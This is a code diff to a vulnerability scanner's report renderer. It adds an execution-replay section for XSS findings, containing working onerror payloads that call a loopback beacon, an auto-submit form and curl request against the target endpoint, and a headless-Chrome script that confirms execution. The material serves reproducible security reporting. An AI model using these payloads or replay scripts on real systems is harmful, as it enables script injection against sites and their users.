@@ -58,7 +58,7 @@ def _parse_poc(evidence: str) -> dict:
     """
     ev = evidence or ""
     out = {"method": "", "url": "", "body": "", "cookie": "", "status": "",
-           "resp_body": "", "detection": "", "escaping": ""}
+           "resp_body": "", "detection": "", "escaping": "", "replay": ""}
     m = re.search(r"^REQUEST: (\S+) (\S+)", ev, re.M)
     if m:
         out["method"], out["url"] = m.group(1).upper(), m.group(2)
@@ -98,6 +98,14 @@ def _parse_poc(evidence: str) -> dict:
     m = re.search(r"^ESCAPING CHECK: (.*)$", ev, re.M)
     if m:
         out["escaping"] = m.group(1).strip()
+    # A19 D3: the stored EXECUTION REPLAY PAYLOAD line (D1/D2 — appended
+    # only on the verbatim branches at detection time). Its presence is
+    # the render gate for the EXECUTION REPLAY section (precision over
+    # recall); the renderer surfaces it as its own line (md) / escaped
+    # paragraph (html).
+    m = re.search(r"^EXECUTION REPLAY PAYLOAD: .*$", ev, re.M)
+    if m:
+        out["replay"] = m.group(0).strip()
     return out
 
 
@@ -922,8 +930,20 @@ def _c1_cvss_line(f: dict, authed: bool) -> dict | None:
     if score <= 0.0:
         return None
     band = _sev_band(score)
-    rating_line = (f"Scanner rating: {stored_sev} (A14 batch rating — the "
-                   f"technical base with PR:L is {band} {score:.1f})")
+    # A19 D4: the pinned BUSINESS-justification clause (report-7 style) —
+    # keyed to the narrowest discriminator (check_id prefix
+    # ``sqli-admin.php-``) on this authed (cookie-carrying) c1 path ONLY;
+    # for every other authed finding the clause is the empty string ->
+    # the rendered line is BYTE-IDENTICAL to A17/A18 (all three A17 C1
+    # pinned substrings preserved by construction).
+    business_clause = ""
+    if str(f.get("check_id") or "").startswith("sqli-admin.php-"):
+        business_clause = ("business case: SQLi on the privileged members "
+                           "table = full credential/PII exposure across all "
+                           "accounts; ")
+    rating_line = (f"Scanner rating: {stored_sev} (A14 batch rating — "
+                   f"{business_clause}the technical base with PR:L is "
+                   f"{band} {score:.1f})")
     return {"label": band, "score": score, "vector": vec,
             "rating_line": rating_line}
 
@@ -963,6 +983,229 @@ _SSRAF_LAUNCHER_ONE = (
     "t.serve_forever(); t.server_close()"
 )
 _SSRAF_LAUNCHER_CMD = 'python3 -c "' + _SSRAF_LAUNCHER_ONE + '"'
+
+#: A19 D3: the pinned EXECUTION REPLAY beacon launcher — the python
+#: one-liner (the ``_SSRAF_LAUNCHER_CMD`` analog, exact ``python3 -c
+#: "…"`` command string). It binds 127.0.0.1 on the pinned port 18199
+#: FIRST, falls back to a kernel-assigned free port ONLY on collision
+#: (the ``try/except OSError`` bind); WRITES THE ACTUAL BOUND PORT to
+#: /tmp/vh_xssbeacon_6d4e2a_port IMMEDIATELY — flushed + fsync'd —
+#: BEFORE serving (the SSRF R1 BUG-2 lesson: the reader never sees an
+#: unbound port); serves 200 + body ``vh_xssbeacon_6d4e2a`` on
+#: /vh-xssbeacon_6d4e2a and 404 otherwise; logs ``METHOD PATH
+#: User-Agent`` of EVERY hit to /tmp/vh_xssbeacon_6d4e2a_hits; and
+#: closes after 40 s. Loopback-only — never 0.0.0.0. The beacon text
+#: itself is the A19 pinned constant (single source in injection.py);
+#: this launcher carries only the token path + the pinned port.
+#: Executable-as-printed (the A1(ix) test runs it as a subprocess).
+_BEACON_PORT_FILE = "/tmp/vh_xssbeacon_6d4e2a_port"
+_BEACON_HITS_FILE = "/tmp/vh_xssbeacon_6d4e2a_hits"
+_BEACON_LAUNCHER_ONE = (
+    "import http.server as H,os,threading\n"
+    "pf='/tmp/vh_xssbeacon_6d4e2a_port'; "
+    "hf='/tmp/vh_xssbeacon_6d4e2a_hits'; tok='/vh-xssbeacon_6d4e2a'\n"
+    "h=lambda self:(lambda p:"
+    "(self.send_response(200 if p==tok else 404),"
+    "self.end_headers(),"
+    "self.wfile.write(b'vh_xssbeacon_6d4e2a' if p==tok else b'not found'),"
+    "open(hf,'a').write(self.command+' '+self.path+' '+"
+    "str(self.headers.get('User-Agent',''))+'\\n')))"
+    "(self.path.split('?')[0])\n"
+    "C=type('K',(H.BaseHTTPRequestHandler,),{'do_GET':h,"
+    "'log_message':staticmethod(lambda *a:None)})\n"
+    "try: t=H.ThreadingHTTPServer(('127.0.0.1',18199),C)\n"
+    "except OSError: t=H.ThreadingHTTPServer(('127.0.0.1',0),C)\n"
+    "port=t.server_address[1]\n"
+    "f=open(pf,'w'); f.write(str(port)+'\\n'); f.flush(); "
+    "os.fsync(f.fileno()); f.close()\n"
+    "threading.Timer(40.0,t.shutdown).start()\n"
+    "t.serve_forever(); t.server_close()"
+)
+_BEACON_LAUNCHER_CMD = 'python3 -c "' + _BEACON_LAUNCHER_ONE + '"'
+
+#: A19 D3: the shared EXECUTION REPLAY block head (pinned — the kill
+#: guard + the CHROME resolution line, INSIDE the printed blocks —
+#: documented environment requirement with binary-name fallback,
+#: Adjudication 13) and the shared tail (the hit check).
+_BEACON_BLOCK_HEAD = (
+    "# stop a listener left over from a previous replay run (same pinned token):\n"
+    "if [ -f /tmp/vh_xssbeacon_6d4e2a_pid ]; then kill \"$(cat /tmp/vh_xssbeacon_6d4e2a_pid)\" 2>/dev/null || true; fi\n"
+    "rm -f /tmp/vh_xssbeacon_6d4e2a_port /tmp/vh_xssbeacon_6d4e2a_hits\n"
+    "\n"
+    "# CHROME: headless Chromium binary (environment requirement) — resolved\n"
+    "# across the common binary names:\n"
+    "CHROME=$(command -v google-chrome || command -v google-chrome-stable || command -v chromium || command -v chromium-browser)\n"
+    "[ -n \"$CHROME\" ] || { echo \"FAIL: no headless chrome/chromium binary on PATH\"; exit 1; }\n"
+    "\n"
+    "# 1) beacon listener — loopback-only (127.0.0.1), deterministic port 18199\n"
+    "#    (free-port fallback ONLY on collision — the ACTUAL bound port is\n"
+    "#    written to the port file IMMEDIATELY, flushed+fsync'd, before\n"
+    "#    serving); serves 200 on /vh-xssbeacon_6d4e2a, 404 otherwise;\n"
+    "#    logs method+path+UA per hit; closes after 40 s:\n"
+)
+_BEACON_BLOCK_MID = (
+    " &\n"
+    "echo $! > /tmp/vh_xssbeacon_6d4e2a_pid\n"
+    "for _ in $(seq 1 50); do [ -s /tmp/vh_xssbeacon_6d4e2a_port ] && break; sleep 0.1; done\n"
+    "PORT=$(cat /tmp/vh_xssbeacon_6d4e2a_port)\n"
+    "echo \"listener on 127.0.0.1:$PORT (token path /vh-xssbeacon_6d4e2a)\"\n"
+)
+_BEACON_BLOCK_TAIL = (
+    "\n"
+    "# 4) hit check — SUCCESS = the token path appears in the hit file:\n"
+    "sleep 1\n"
+    "cat /tmp/vh_xssbeacon_6d4e2a_hits\n"
+)
+
+
+def _xss_exec_block(action: str, field: str) -> str:
+    """A19 D3: the XSS-LOGIN EXECUTION REPLAY block (pinned template,
+    the derived slots — ``action`` = the PoC URL, ``field`` = the PoC
+    field — substituted; verified executable-as-printed, 2026-11-29)."""
+    return (
+        _BEACON_BLOCK_HEAD
+        + _BEACON_LAUNCHER_CMD + _BEACON_BLOCK_MID
+        + "\n"
+        "# 2) local auto-submit form (action = the live login endpoint of 3.2; the\n"
+        "#    PoC field carries the beacon — double-quotes entity-escaped, exactly\n"
+        "#    as the smoke-verified template):\n"
+        "cat > /tmp/vh_xss_exec_login.html <<'HTML'\n"
+        '<html><body><form id="f" action="' + action + '" method="POST">\n'
+        '<input name="user_name" value="victim">\n'
+        '<input name="' + field + '" value="<img src=x onerror=&quot;fetch(\'http://127.0.0.1:18199/vh-xssbeacon_6d4e2a\')&quot;">">\n'
+        "</form><script>document.getElementById('f').submit();</script></body></html>\n"
+        "HTML\n"
+        "\n"
+        "# 3) headless browser loads the local form -> the target reflects the\n"
+        "#    beacon UNESCAPED into the login response -> the browser EXECUTES it\n"
+        "#    -> the listener records the token path:\n"
+        "timeout 60 \"$CHROME\" --headless=new --no-sandbox --disable-gpu --virtual-time-budget=8000 --dump-dom 'file:///tmp/vh_xss_exec_login.html' > /tmp/vh_xss_exec_login_dom.html 2>/dev/null\n"
+        + _BEACON_BLOCK_TAIL
+    )
+
+
+def _jxss_exec_block(base: str, view: str) -> str:
+    """A19 D3: the JSONXSS EXECUTION REPLAY block (pinned template, the
+    derived slots — ``base`` = the PoC /api/comment URL, ``view`` =
+    base + /view — substituted; verified executable-as-printed,
+    2026-11-29)."""
+    return (
+        _BEACON_BLOCK_HEAD
+        + _BEACON_LAUNCHER_CMD + _BEACON_BLOCK_MID
+        + "\n"
+        "# 2) store the beacon through the vulnerable JSON endpoint (exactly the\n"
+        "#    detection request shape of 3.2 — the body file keeps the JSON\n"
+        "#    quoting exact):\n"
+        "cat > /tmp/vh_xssbeacon_jsonxss_body.json <<'EOF'\n"
+        '{"body":"<img src=x onerror=\\"fetch(\'http://127.0.0.1:18199/vh-xssbeacon_6d4e2a\')\\">"}\n'
+        "EOF\n"
+        "curl -sS -o /dev/null -w '%{http_code}\\n' -X POST " + base + " -H 'Content-Type: application/json' --data @/tmp/vh_xssbeacon_jsonxss_body.json\n"
+        "\n"
+        "# 3) headless browser loads the companion view (the pinned view is a\n"
+        "#    NO-PARAMETER list page rendering every stored comment — no id needed)\n"
+        "#    -> the stored beacon is served UNESCAPED -> the browser EXECUTES it\n"
+        "#    -> the listener records the token path:\n"
+        "timeout 60 \"$CHROME\" --headless=new --no-sandbox --disable-gpu --virtual-time-budget=8000 --dump-dom '" + view + "' > /tmp/vh_xssbeacon_jsonxss_dom.html 2>/dev/null\n"
+        + _BEACON_BLOCK_TAIL
+    )
+
+
+def _exec_replay_block(f: dict, poc: dict) -> str:
+    """A19 D3: the EXECUTION REPLAY bash block, DERIVED from the finding's
+    own context (the pinned template + the derived slots).
+
+    Render gate (pinned — precision over recall): the finding's STORED
+    evidence contains ``EXECUTION REPLAY PAYLOAD:`` (which D1/D2 append
+    only on the verbatim branches) — automatically safe for seeded
+    findings without the line (Adjudication 7). Derivation slots: the
+    xss form ``action`` = the PoC URL (evidence ``REQUEST:`` line), the
+    beacon input's ``name`` = the PoC field (``REQUEST_BODY:`` first
+    field); the jsonxss base = the PoC URL with the trailing
+    ``/api/comment`` kept, the view = that endpoint + ``/view``. The
+    pinned constants (port 18199, token, payload, file names) are never
+    derived. Returns '' when the gate is closed or the context is
+    missing (the renderer skips the section).
+    """
+    ev = f.get("evidence") or ""
+    if "EXECUTION REPLAY PAYLOAD:" not in ev:
+        return ""
+    cat = f.get("category") or ""
+    url = (poc.get("url") or "").strip()
+    if not url:
+        return ""
+    if cat == "jsonxss":
+        return _jxss_exec_block(url, url + "/view")
+    if cat == "injection":
+        field = ""
+        body = (poc.get("body") or "").strip()
+        if body:
+            field = body.split("&", 1)[0].split("=", 1)[0].strip()
+        if not field:
+            return ""
+        return _xss_exec_block(url, field)
+    return ""
+
+
+#: A19 D3: the pinned section prose (both sections, md + html).
+_EXEC_REPLAY_PROSE_1 = (
+    "This replay uses a real headless browser; the scanner itself is "
+    "headless and records the unescaped-sink evidence. Execution is "
+    "demonstrated by this replay, exactly as the SSRF canary replay "
+    "demonstrates the server-side fetch.")
+_EXEC_REPLAY_PROSE_2 = (
+    "The beacon listener binds 127.0.0.1 on the pinned port 18199 "
+    "(free-port fallback ONLY on collision — the ACTUAL bound port is "
+    "written to /tmp/vh_xssbeacon_6d4e2a_port IMMEDIATELY, "
+    "flushed+fsync'd, before serving), serves 200 on "
+    "/vh-xssbeacon_6d4e2a (404 otherwise), logs method+path+UA of each "
+    "hit to /tmp/vh_xssbeacon_6d4e2a_hits, and closes after 40 s. "
+    "Environment requirement: a headless Chromium binary (google-chrome "
+    "| google-chrome-stable | chromium | chromium-browser — the block "
+    "resolves the name). Run the block below EXACTLY AS PRINTED:")
+_EXEC_HIT_PROSE = (
+    "Expected hit (a line starting with the pinned token path appears in "
+    "/tmp/vh_xssbeacon_6d4e2a_hits — the User-Agent varies by Chrome "
+    "build; the count may vary, the token path is the criterion):")
+_EXEC_HIT_EXPECTED = (
+    "GET /vh-xssbeacon_6d4e2a <User-Agent of the headless browser>")
+
+
+def _exec_replay_md(num: str, block: str) -> list[str]:
+    """A19 D3: the EXECUTION REPLAY section lines (md) — the pinned
+    prose + the bash block (fenced) + the expected-hit fence."""
+    return [
+        "",
+        f"### {num} EXECUTION REPLAY (live browser)",
+        "",
+        _EXEC_REPLAY_PROSE_1,
+        "",
+        _EXEC_REPLAY_PROSE_2,
+        "",
+        "```bash",
+        *block.splitlines(),
+        "```",
+        "",
+        _EXEC_HIT_PROSE,
+        "",
+        "```text",
+        _EXEC_HIT_EXPECTED,
+        "```",
+    ]
+
+
+def _exec_replay_html(num: str, block: str) -> str:
+    """A19 D3: the EXECUTION REPLAY section (html twin) — ZERO literal
+    triple-backticks; the block and the expected-hit line are ESCAPED
+    (``_e``) — no raw ``<img src=x onerror=`` tag anywhere in the
+    .html (the report must not carry a live-executable snippet)."""
+    return (
+        f"<h3>{num} EXECUTION REPLAY (live browser)</h3>"
+        "<p>" + _e(_EXEC_REPLAY_PROSE_1) + "</p>"
+        "<p>" + _e(_EXEC_REPLAY_PROSE_2) + "</p>"
+        "<pre>" + _e(block) + "</pre>"
+        "<p>" + _e(_EXEC_HIT_PROSE) + "</p>"
+        "<pre>" + _e(_EXEC_HIT_EXPECTED) + "</pre>"
+    )
 
 
 def _ssrf_replay(f: dict, poc: dict) -> dict:
@@ -1147,6 +1390,16 @@ def _md(site: dict, day: str, generated: str, f: dict) -> str:
                 sr["expected"],
                 "```",
             ]
+    # A19 D3 (Phase 4): the JSONXSS EXECUTION REPLAY (live browser)
+    # section (additive, jsonxss category only — the A16/A18 jsonxss
+    # needles stay present unchanged; appended AFTER the
+    # '### 3.5 Class evidence (captured verbatim)' block — the same
+    # additive mechanism as the A17 C3 SSRF 3.6 section; the D2
+    # evidence line is already rendered verbatim in that block).
+    if (f.get("category") or "") == "jsonxss":
+        blk = _exec_replay_block(f, poc)
+        if blk:
+            a16_section += _exec_replay_md("3.6", blk)
     if dual:
         # A15 Scope 5: exact request + response per member session, each
         # with its own cookie (derived — the single-session path below is
@@ -1217,7 +1470,26 @@ def _md(site: dict, day: str, generated: str, f: dict) -> str:
         if poc.get("escaping"):
             # A17 C2 (Phase 4): the stored ESCAPING CHECK line, rendered
             # from the finding's own evidence (additive line only).
-            lines += ["", f"ESCAPING CHECK: {poc['escaping']}"]
+            esc = [f"ESCAPING CHECK: {poc['escaping']}"]
+            # A19 D3: the stored D1 line — IMMEDIATELY AFTER the
+            # ESCAPING CHECK line (consecutive lines; the A6 pin).
+            if poc.get("replay"):
+                esc.append(poc["replay"])
+            lines += [""] + esc
+        elif (poc.get("replay")
+                and (f.get("category") or "") == "injection"):
+            # A19 D3 (xss finding without an ESCAPING line — the line
+            # still renders as its own line; jsonxss findings carry the
+            # line in the verbatim 3.5 class-evidence block instead).
+            lines += ["", poc["replay"]]
+        # A19 D3: the XSS EXECUTION REPLAY (live browser) section —
+        # after the ESCAPING CHECK line, immediately before
+        # '## 4. Remediation' (injection category only; the gate is
+        # the stored evidence line — precision over recall).
+        if (f.get("category") or "") == "injection":
+            blk = _exec_replay_block(f, poc)
+            if blk:
+                lines += _exec_replay_md("3.5", blk)
         lines += a16_section + ["", "## 4. Remediation", ""]
     lines += [
         f.get("remediation") or "Apply the standard remediation for this "
@@ -1278,6 +1550,18 @@ def _poc_section_html(f: dict, sessions: list[dict]) -> str:
     """
     if len(sessions) < 2:
         poc = sessions[0]
+        # A19 D3: derived once (gate + derivation), reused for the
+        # escaped payload paragraph and the 3.5 section (injection
+        # category only — the jsonxss twin carries the line in the
+        # verbatim 3.5 class-evidence block; the html twin of the md
+        # section sits after the ESCAPING CHECK paragraph, ZERO literal
+        # ``` fences).
+        blk = ""
+        replay_p = ""
+        if (f.get("category") or "") == "injection":
+            blk = _exec_replay_block(f, poc)
+            replay_p = (f"<p>{_e(poc['replay'])}</p>"
+                        if poc.get("replay") else "")
         # The exact A13/A14 markup, byte-for-byte (template-identical): the
         # \n separators match the original _html template lines.
         return (
@@ -1297,6 +1581,11 @@ def _poc_section_html(f: dict, sessions: list[dict]) -> str:
             # A17 C2 (Phase 4): the stored ESCAPING CHECK line (additive).
             + (f"<p>ESCAPING CHECK: {_e(poc['escaping'])}</p>"
                if poc.get("escaping") else "")
+            # A19 D3: the stored D1 line — ESCAPED (never a raw
+            # '<img src=x onerror=' tag in the .html), IMMEDIATELY
+            # AFTER the ESCAPING CHECK paragraph (xss finding only).
+            + replay_p
+            + (_exec_replay_html("3.5", blk) if blk else "")
         )
     h = "<h3>3.2 Exact requests</h3>"
     for i, s in enumerate(sessions, 1):
@@ -1383,6 +1672,15 @@ def _html(site: dict, day: str, generated: str, f: dict) -> str:
             "<h3>3.5 Class evidence (captured verbatim)</h3>"
             "<pre>" + _e((f.get("evidence") or "").strip()) + "</pre>"
         )
+    # A19 D3 (Phase 4): the JSONXSS EXECUTION REPLAY (live browser)
+    # section (html twin of the md 3.6 section — AFTER the
+    # '3.5 Class evidence' block, the same additive mechanism as the
+    # A17 C3 SSRF section; the block is ESCAPED — ZERO literal ```
+    # fences, no raw '<img src=x onerror=' tag).
+    if (f.get("category") or "") == "jsonxss":
+        blk = _exec_replay_block(f, poc)
+        if blk:
+            poc_section += _exec_replay_html("3.6", blk)
     # A17 C3 (Phase 4): the SSRF SELF-CONTAINED REPLAY section (additive,
     # SSRF category only — the A16 SSRF needles stay present unchanged).
     # R1 BUG-2: one EXECUTABLE-AS-PRINTED block — background launcher,
